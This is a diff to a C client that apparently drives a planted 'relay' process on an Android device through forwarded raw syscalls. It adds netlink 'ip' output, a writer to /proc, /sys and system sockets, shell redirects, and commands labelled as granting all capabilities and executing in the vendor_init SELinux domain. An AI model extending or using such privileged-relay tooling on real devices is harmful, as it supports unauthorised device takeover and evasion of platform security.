+        fprintf(stderr, "ip: socket(AF_NETLINK): %s\n", errno_str((int)-nlfd));
+        return 1;
+    }
+
+    int want_link = (!subcmd || strcmp(subcmd, "addr") == 0 ||
+                     strcmp(subcmd, "a") == 0 || strcmp(subcmd, "address") == 0 ||
+                     strcmp(subcmd, "link") == 0 || strcmp(subcmd, "l") == 0);
+
+    relay_nl_dump(sock, nlfd, RTM_GETLINK, family ? family : AF_PACKET);
+    if (want_link)
+        relay_nl_foreach(sock, nlfd, handle_link, dev_filter);
+    else
+        relay_nl_foreach(sock, nlfd, handle_link, "\x01");
+    relay_close(sock, nlfd);
+
+    if (!subcmd || strcmp(subcmd, "addr") == 0 || strcmp(subcmd, "a") == 0 ||
+        strcmp(subcmd, "address") == 0) {
+        nlfd = relay_nl_open(sock);
+        if (nlfd < 0) return 1;
+        relay_nl_dump(sock, nlfd, RTM_GETADDR, family ? family : AF_UNSPEC);
+        relay_nl_foreach(sock, nlfd, handle_addr, dev_filter);
+        relay_close(sock, nlfd);
+    } else if (strcmp(subcmd, "link") == 0 || strcmp(subcmd, "l") == 0) {
+        /* already printed */
+    } else if (strcmp(subcmd, "route") == 0 || strcmp(subcmd, "r") == 0 ||
+               strcmp(subcmd, "ro") == 0) {
+        nlfd = relay_nl_open(sock);
+        if (nlfd < 0) return 1;
+        relay_nl_dump(sock, nlfd, RTM_GETROUTE, family ? family : AF_INET);
+        relay_nl_foreach(sock, nlfd, handle_route, NULL);
+        relay_close(sock, nlfd);
+    } else if (strcmp(subcmd, "neigh") == 0 || strcmp(subcmd, "n") == 0 ||
+               strcmp(subcmd, "neighbor") == 0 || strcmp(subcmd, "neighbour") == 0) {
+        nlfd = relay_nl_open(sock);
+        if (nlfd < 0) return 1;
+        struct { struct nlmsghdr nlh; struct ndmsg ndm; } nreq;
+        memset(&nreq, 0, sizeof(nreq));
+        nreq.nlh.nlmsg_len = sizeof(nreq);
+        nreq.nlh.nlmsg_type = RTM_GETNEIGH;
+        nreq.nlh.nlmsg_flags = NLM_F_REQUEST | NLM_F_DUMP;
+        nreq.ndm.ndm_family = (unsigned char)(family ? family : AF_UNSPEC);
+        relay_write(sock, nlfd, &nreq, sizeof(nreq));
+        relay_nl_foreach(sock, nlfd, handle_neigh, NULL);
+        relay_close(sock, nlfd);
+    } else if (strcmp(subcmd, "rule") == 0 || strcmp(subcmd, "ru") == 0) {
+        nlfd = relay_nl_open(sock);
+        if (nlfd < 0) return 1;
+        relay_nl_dump(sock, nlfd, RTM_GETRULE, family ? family : AF_INET);
+        relay_nl_foreach(sock, nlfd, handle_rule, NULL);
+        relay_close(sock, nlfd);
+    } else {
+        fprintf(stderr, "ip: unknown subcommand '%s'\n", subcmd);
+        return 1;
+    }
+
+    return 0;
+}
+
+/* ═══════════════════════════════════════════════════════════════════════════
+ * dw — native write to sockets, chr_files, /proc, /sys via relay
+ * ═══════════════════════════════════════════════════════════════════════════ */
+
+static int cmd_dw(int sock, int argc, char *argv[]) {
+    if (argc < 3) {
+        fprintf(stderr,
+            "dw — native write to sockets, chr_files, /proc, /sys via relay\n"
+            "Usage:\n"
+            "  dw <path> <data...>          write text (+ trailing newline)\n"
+            "  dw -n <path> <data...>       write text (no trailing newline)\n"
+            "  dw -x <path> <hexstring>     write hex-encoded bytes\n"
+            "  dw -r <path> <data...>       write, then read+print response\n"
+            "  Flags combine: dw -rn /dev/socket/foo hello\n"
+            "\n"
+            "Auto-detects target type:\n"
+            "  @name          → abstract Unix socket (connect+write)\n"
+            "  /dev/socket/*  → Unix stream socket  (connect+write)\n"
+            "  S_IFSOCK stat  → Unix stream socket  (connect+write)\n"
+            "  otherwise      → file open+write (chr, /proc, /sys, etc.)\n"
+            "\n"
+            "Examples:\n"
+            "  dw /sys/class/leds/lcd-backlight/brightness 128\n"
+            "  dw -r /dev/socket/property_service ...\n"
+            "  dw -x /dev/urandom 48656c6c6f0a\n"
+            "  dw -rn @dfi_init '{\"cmd\":\"test\"}'\n");
+        return 1;
+    }
+
+    int hex_mode = 0, read_resp = 0, no_newline = 0;
+    const char *target = NULL;
+    int data_start = 0;
+
+    for (int i = 1; i < argc; i++) {
+        if (argv[i][0] == '-' && !target) {
+            for (const char *f = argv[i] + 1; *f; f++) {
+                switch (*f) {
+                    case 'x': hex_mode = 1; break;
+                    case 'r': read_resp = 1; break;
+                    case 'n': no_newline = 1; break;
+                    default:
+                        fprintf(stderr, "dw: unknown flag '-%c'\n", *f);
+                        return 1;
+                }
+            }
+        } else if (!target) {
+            target = argv[i];
+            data_start = i + 1;
+            break;
+        }
+    }
+
+    if (!target || data_start >= argc) {
+        fprintf(stderr, "dw: missing target or data\n");
+        return 1;
+    }
+
+    uint8_t wbuf[DATA_SIZE];
+    size_t wlen = 0;
+
+    if (hex_mode) {
+        const char *hex = argv[data_start];
+        size_t hlen = strlen(hex);
+        for (size_t h = 0; h + 1 < hlen && wlen < DATA_SIZE; h += 2) {
+            unsigned int byte;
+            if (sscanf(hex + h, "%2x", &byte) != 1) {
+                fprintf(stderr, "dw: bad hex at offset %zu\n", h);
+                return 1;
+            }
+            wbuf[wlen++] = (uint8_t)byte;
+        }
+    } else {
+        for (int i = data_start; i < argc; i++) {
+            if (i > data_start && wlen < DATA_SIZE)
+                wbuf[wlen++] = ' ';
+            size_t alen = strlen(argv[i]);
+            size_t copy = alen;
+            if (wlen + copy > DATA_SIZE) copy = DATA_SIZE - wlen;
+            memcpy(wbuf + wlen, argv[i], copy);
+            wlen += copy;
+        }
+        if (!no_newline && wlen < DATA_SIZE)
+            wbuf[wlen++] = '\n';
+    }
+
+    char abs[CWD_SIZE];
+    int is_abstract = (target[0] == '@');
+    if (is_abstract) {
+        strncpy(abs, target, CWD_SIZE - 1);
+        abs[CWD_SIZE - 1] = '\0';
+    } else {
+        resolve_path(target, abs);
+    }
+
+    int is_sock = is_abstract;
+    if (!is_sock && strncmp(abs, "/dev/socket/", 12) == 0)
+        is_sock = 1;
+    if (!is_sock) {
+        uint8_t sb[128];
+        memset(sb, 0, sizeof(sb));
+        if (relay_fstatat(sock, abs, sb, sizeof(sb)) >= 0) {
+            if ((unpack_u32(sb + 16) & 0xF000) == 0xC000)
+                is_sock = 1;
+        }
+    }
+
+    if (is_sock) {
+        int64_t sfd = send_syscall(sock, SYS_socket,
+            MY_AF_UNIX, MY_SOCK_STREAM, 0, 0, 0, 0,
+            0, NULL, 0, NULL, 0);
+        if (sfd < 0) {
+            fprintf(stderr, "dw: socket(AF_UNIX): %s\n",
+                    sfd == INT64_MIN ? "relay error" : errno_str((int)(-sfd)));
+            return 1;
+        }
+
+        int64_t cr = relay_connect_unix(sock, sfd, abs);
+        if (cr < 0) {
+            fprintf(stderr, "dw: connect(%s): %s\n", abs,
+                    cr == INT64_MIN ? "relay error" : errno_str((int)(-cr)));
+            relay_close(sock, sfd);
+            return 1;
+        }
+
+        int64_t wr = relay_write(sock, sfd, wbuf, wlen);
+        if (wr < 0) {
+            fprintf(stderr, "dw: write: %s\n",
+                    wr == INT64_MIN ? "relay error" : errno_str((int)(-wr)));
+            relay_close(sock, sfd);
+            return 1;
+        }
+        printf("dw: wrote %lld bytes to %s (socket)\n", (long long)wr, abs);
+
+        if (read_resp) {
+            for (;;) {
+                uint8_t rbuf[DATA_SIZE];
+                int64_t n = relay_read(sock, sfd, rbuf, DATA_SIZE);
+                if (n == INT64_MIN || n <= 0) break;
+                fwrite(rbuf, 1, (size_t)n, stdout);
+            }
+            fflush(stdout);
+        }
+
+        relay_close(sock, sfd);
+    } else {
+        int64_t fd = relay_openat(sock, abs, MY_O_WRONLY, 0);
+        if (fd < 0)
+            fd = relay_openat(sock, abs, MY_O_RDWR, 0);
+        if (fd < 0) {
+            fprintf(stderr, "dw: open(%s): %s\n", abs, errno_str((int)(-fd)));
+            return 1;
+        }
+
+        int64_t wr = relay_write(sock, fd, wbuf, wlen);
+        if (wr < 0) {
+            fprintf(stderr, "dw: write(%s): %s\n", abs,
+                    wr == INT64_MIN ? "relay error" : errno_str((int)(-wr)));
+            relay_close(sock, fd);
+            return 1;
+        }
+        printf("dw: wrote %lld bytes to %s\n", (long long)wr, abs);
+
+        if (read_resp) {
+            relay_lseek(sock, fd, 0, 0);
+            for (;;) {
+                uint8_t rbuf[DATA_SIZE];
+                int64_t n = relay_read(sock, fd, rbuf, DATA_SIZE);
+                if (n == INT64_MIN || n <= 0) break;
+                fwrite(rbuf, 1, (size_t)n, stdout);
+            }
+            fflush(stdout);
+        }
+
+        relay_close(sock, fd);
+    }
+
+    return 0;
+}
+
+/* ═══════════════════════════════════════════════════════════════════════════
  * Dispatch table
  * ═══════════════════════════════════════════════════════════════════════════ */
 
@@ -15033,7 +16318,7 @@ static const command_t commands[] = {
     {"free",        cmd_free,       "free"},
     {"uname",       cmd_uname,      "uname [-a]"},
     {"hostname",    cmd_hostname,   "hostname"},
-    {"dmesg",       cmd_dmesg,      "dmesg"},
+    {"dmesg",       cmd_dmesg,      "dmesg [-Ccrt] [-T] [-n LEVEL]"},
     {"date",        cmd_date,       "date"},
     {"sleep",       cmd_sleep_cmd,  "sleep <seconds>"},
     {"nproc",       cmd_nproc,      "nproc"},
@@ -15052,6 +16337,7 @@ static const command_t commands[] = {
     {"taskset",     cmd_taskset,    "taskset [-p] <mask> <pid>"},
     {"ulimit",      cmd_ulimit,     "ulimit [-a] [-n|-u|-s|-...] [value]"},
     {"getcap",      cmd_getcap,     "getcap [-p] <pid>"},
+    {"init_su",     cmd_initsu,     "init_su (grant all capabilities to relay child)"},
     {"tty",         cmd_tty,        "tty"},
 
     /* SELinux */
@@ -15064,6 +16350,7 @@ static const command_t commands[] = {
     {"netstat",     cmd_netstat,    "netstat"},
     {"ss",          cmd_netstat,    "ss"},
     {"ifconfig",    cmd_ifconfig,   "ifconfig"},
+    {"ip",          cmd_ip,         "ip [-4|-6] addr|link|route|neigh|rule [show] [dev NAME]"},
 
     /* Block devices */
     {"blockdev",    cmd_blockdev,   "blockdev --getsize64|--getro <dev>"},
@@ -15107,6 +16394,8 @@ static const command_t commands[] = {
     /* Init-specific / system control */
     {"exec",        cmd_dexec,      "exec [-d domain|path] <binary> [args] (domain-transitioning exec)"},
     {"dexec",       cmd_dexec,      "dexec [-d domain|path] <binary> [args] (domain-transitioning exec)"},
+    {"vendor_init", cmd_vendor_init, "vendor_init <binary> [args...] (exec as vendor_init domain)"},
+    {"dw",          cmd_dw,         "dw [-xrn] <target> <data> (native socket/chr/proc/sys writer)"},
     {"raw",         cmd_raw,        "raw <syscall_nr> [x0..x5]"},
     {"reboot",      cmd_reboot,     "reboot [-p|poweroff|soft]"},
     {"unshare",     cmd_unshare,    "unshare [-m] [-u] [-i] [-n] [-p] [-U]"},
@@ -15150,6 +16439,72 @@ static uint32_t parse_ipv4(const char *str) {
     if (sscanf(str, "%u.%u.%u.%u", &a, &b, &c, &d) != 4) return 0;
     if (a > 255 || b > 255 || c > 255 || d > 255) return 0;
     return (uint32_t)((a) | (b << 8) | (c << 16) | (d << 24));
+}
+
+/*
+ * handle_redirect — universal output redirect for all relay commands.
+ *
+ * Captures a command's stdout into a memfd (anonymous in-memory file),
+ * then writes the captured output to the destination file on the relay
+ * filesystem.  Works for ANY command — no per-command redirect code needed.
+ *
+ * memfd_create (syscall 279) avoids pipe buffer deadlocks and fork
+ * complexity: it's a real fd that grows dynamically, so arbitrarily
+ * large outputs are buffered without blocking.
+ */
+static int handle_redirect(int *sock, const char *cmd_str,
+                           const char *dest_path, int append) {
+    char abs[CWD_SIZE];
+    resolve_path(dest_path, abs);
+
+    int memfd = (int)syscall(__NR_memfd_create, "redir", (unsigned int)0);
+    if (memfd < 0) {
+        fprintf(stderr, "redirect: memfd_create: %s\n", strerror(errno));
+        return 1;
+    }
+
+    int saved_stdout = dup(STDOUT_FILENO);
+    if (saved_stdout < 0) {
+        close(memfd);
+        fprintf(stderr, "redirect: dup: %s\n", strerror(errno));
+        return 1;
+    }
+    dup2(memfd, STDOUT_FILENO);
+
+    char cmd_copy[INPUT_BUF_SIZE];
+    strncpy(cmd_copy, cmd_str, INPUT_BUF_SIZE - 1);
+    cmd_copy[INPUT_BUF_SIZE - 1] = '\0';
+    int rc = dispatch_line(sock, cmd_copy);
+    fflush(stdout);
+
+    dup2(saved_stdout, STDOUT_FILENO);
+    close(saved_stdout);
+
+    off_t captured = lseek(memfd, 0, SEEK_END);
+    if (captured <= 0) {
+        close(memfd);
+        return rc;
+    }
+    lseek(memfd, 0, SEEK_SET);
+
+    int oflags = MY_O_WRONLY | MY_O_CREAT | (append ? MY_O_APPEND : MY_O_TRUNC);
+    int64_t dest_fd = relay_openat(*sock, abs, oflags, 0644);
+    if (dest_fd < 0) {
+        fprintf(stderr, "redirect: %s: %s\n", abs, errno_str((int)(-dest_fd)));
+        close(memfd);
+        return 1;
+    }
+
+    uint8_t xbuf[DATA_SIZE];
+    ssize_t nr;
+    while ((nr = read(memfd, xbuf, DATA_SIZE)) > 0) {
+        int64_t w = relay_write(*sock, dest_fd, xbuf, (size_t)nr);
+        if (w < 0) break;
+    }
+
+    relay_close(*sock, dest_fd);
+    close(memfd);
+    return rc;
 }
 
 /*
@@ -15205,10 +16560,13 @@ static int handle_echo_nc_pipe(int sock, const char *left, const char *right) {
 
     /* Skip "nc", then parse flags and positional args */
     int positional = 0;
+    int is_unix_sock = 0;
     for (int i = 1; i < nc_argc; i++) {
         if (strcmp(nc_argv[i], "-w") == 0 && i + 1 < nc_argc) {
             timeout_sec = atoi(nc_argv[++i]);
             if (timeout_sec <= 0) timeout_sec = 5;
+        } else if (strcmp(nc_argv[i], "-U") == 0) {
+            is_unix_sock = 1;
         } else if (nc_argv[i][0] == '-') {
             /* skip other flags */
         } else if (positional == 0) {
@@ -15218,6 +16576,50 @@ static int handle_echo_nc_pipe(int sock, const char *left, const char *right) {
             port = atoi(nc_argv[i]);
             positional++;
         }
+    }
+
+    if (is_unix_sock) {
+        if (!host) {
+            fprintf(stderr, "nc -U: missing socket path\n");
+            return 1;
+        }
+        const char *sock_path = host;
+
+        int64_t nsock = send_syscall(sock, SYS_socket,
+            MY_AF_UNIX, MY_SOCK_STREAM, 0, 0, 0, 0,
+            0, NULL, 0, NULL, 0);
+        if (nsock < 0) {
+            fprintf(stderr, "nc: socket(AF_UNIX): %s\n",
+                    nsock == INT64_MIN ? "relay error" : errno_str((int)(-nsock)));
+            return 1;
+        }
+
+        int64_t cr = relay_connect_unix(sock, nsock, sock_path);
+        if (cr < 0) {
+            fprintf(stderr, "nc: connect(%s): %s\n", sock_path,
+                    cr == INT64_MIN ? "relay error" : errno_str((int)(-cr)));
+            relay_close(sock, nsock);
+            return 1;
+        }
+
+        int64_t w = relay_write(sock, nsock, data_buf, data_len);
+        if (w < 0) {
+            fprintf(stderr, "nc: write: %s\n",
+                    w == INT64_MIN ? "relay error" : errno_str((int)(-w)));
+            if (w != INT64_MIN) relay_close(sock, nsock);
+            return 1;
+        }
+
+        uint8_t rbuf[DATA_SIZE];
+        for (;;) {
+            int64_t n = relay_read(sock, nsock, rbuf, DATA_SIZE);
+            if (n == INT64_MIN || n <= 0) break;
+            fwrite(rbuf, 1, (size_t)n, stdout);
+        }
+        fflush(stdout);
+
+        relay_close(sock, nsock);
+        return 1;
     }
 
     if (!host || port <= 0 || port > 65535) {
@@ -15285,7 +16687,6 @@ static int handle_echo_nc_pipe(int sock, const char *left, const char *right) {
         if (n == INT64_MIN) break;
         if (n <= 0) break;
         fwrite(rbuf, 1, (size_t)n, stdout);
-        if ((size_t)n < DATA_SIZE) break;
     }
     fflush(stdout);
 
@@ -15377,6 +16778,28 @@ static int dispatch_line(int *sock, const char *line) {
 
     char *trimmed = trim(buf);
     if (*trimmed == '\0') return 0;
+
+    /* ── Semicolon (;) — sequential command separator ──
+     * Lowest precedence: split at last unquoted ';' first.
+     * Run left unconditionally, then run right unconditionally.
+     * POSIX: ';' is lower priority than && / || */
+    {
+        int in_single = 0, in_double = 0;
+        char *split = NULL;
+        for (char *p = trimmed; *p; p++) {
+            if (*p == '\'' && !in_double) { in_single = !in_single; continue; }
+            if (*p == '"' && !in_single)  { in_double = !in_double; continue; }
+            if (in_single || in_double) continue;
+            if (*p == ';') split = p;
+        }
+        if (split) {
+            *split = '\0';
+            const char *right_seg = split + 1;
+            int left_rc = dispatch_line(sock, trimmed);
+            if (left_rc == DISPATCH_EXIT) return DISPATCH_EXIT;
+            return dispatch_line(sock, right_seg);
+        }
+    }
 
     /* ── Compound command handling (&&, ||) ──
      *
@@ -15498,6 +16921,47 @@ static int dispatch_line(int *sock, const char *line) {
 
             /* Bug 2: Generic local pipe — relay executes left, client pipes through right */
             return handle_pipe(sock, left_cmd, right_cmd);
+        }
+    }
+
+    /* ── Output redirect (>, >>) — universal for all commands ──
+     * Scan for the LAST unquoted '>' or '>>' (not inside quotes).
+     * Captures the command's stdout via memfd and writes to the relay file. */
+    {
+        int in_single = 0, in_double = 0;
+        char *redir_pos = NULL;
+        int redir_type = 0;
+
+        for (char *p = trimmed; *p; p++) {
+            if (*p == '\'' && !in_double) { in_single = !in_single; continue; }
+            if (*p == '"' && !in_single)  { in_double = !in_double; continue; }
+            if (in_single || in_double) continue;
+
+            if (*p == '>' && *(p + 1) == '>') {
+                redir_pos = p;
+                redir_type = 2;
+                p++;
+            } else if (*p == '>') {
+                redir_pos = p;
+                redir_type = 1;
+            }
+        }
+
+        if (redir_pos) {
+            *redir_pos = '\0';
+            const char *dest = redir_pos + redir_type;
+            while (*dest == ' ' || *dest == '\t') dest++;
+
+            if (*dest == '\0') {
+                fprintf(stderr, "syntax error: missing redirect target\n");
+                return 1;
+            }
+
+            char *dest_end = (char *)dest + strlen(dest) - 1;
+            while (dest_end > dest && (*dest_end == ' ' || *dest_end == '\t'))
+                *dest_end-- = '\0';
+
+            return handle_redirect(sock, trimmed, dest, redir_type == 2);
         }
     }
 
@@ -15807,6 +17271,9 @@ static int connect_and_identify(int *sock_out, int quiet) {
      * Try a quick non-blocking probe before the full connect_with_retry path.
      * If the relay is alive and responsive, reuse it — no new frag needed.
      * This prevents dual relay children (zombie + live, port conflicts). */
+
+    int sock = -1;
+
     if (!quiet) printf("Probing for existing relay at @%s...\n", SOCKET_NAME);
     int probe_sock = probe_existing_relay();
     if (probe_sock >= 0) {
@@ -15859,9 +17326,14 @@ static int connect_and_identify(int *sock_out, int quiet) {
 fresh_connect:
     /* No existing relay found — proceed with normal connect (requires frag) */
     if (!quiet) printf("No existing relay found. Connecting to @%s...\n", SOCKET_NAME);
-
-    int sock = connect_with_retry();
+    sock = connect_with_retry();
     if (sock < 0) return 1;
+
+    /* ── Identification ──
+     *
+     * At this point `sock` is a connected, non-probed socket from either
+     * connect_with_retry().  Verify the relay
+     * is responsive and display identity information. */
 
     int64_t uid = send_syscall(sock, SYS_getuid, 0,0,0,0,0,0, 0, NULL,0, NULL,0);
     if (uid == INT64_MIN) {
